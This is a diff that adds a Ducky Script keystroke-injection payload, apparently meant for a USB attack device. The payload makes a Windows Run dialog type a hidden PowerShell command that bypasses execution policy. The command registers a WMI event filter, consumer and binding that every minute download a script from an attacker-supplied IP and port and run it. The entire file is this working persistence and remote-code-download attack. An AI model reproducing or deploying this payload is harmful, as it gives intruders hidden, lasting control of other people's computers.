@@ -1,0 +1,16 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$q='SELECT * FROM __InstanceModificationEvent WITHIN
+STRING  60 WHERE TargetInstance ISA "Win32_PerfFormattedData_PerfOS_System"';Set-WmiInstance
+STRING  -Namespace root\subscription -Class __EventFilter -Arguments
+STRING  @{Name='PF';EventNameSpace='root\cimv2';QueryLanguage='WQL';Query=$q}|Out-Null;Set-WmiInstance
+STRING  -Namespace root\subscription -Class CommandLineEventConsumer -Arguments
+STRING  @{Name='PC';CommandLineTemplate='powershell -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'}|Out-Null;Set-WmiInstance
+STRING  -Namespace root\subscription -Class __FilterToConsumerBinding -Arguments
+STRING  @{Filter=(Get-WmiObject -Namespace root\subscription -Class __EventFilter -Filter
+STRING  "Name='PF'");Consumer=(Get-WmiObject -Namespace root\subscription -Class
+STRING  CommandLineEventConsumer -Filter "Name='PC'")}|Out-Null"
+ENTER
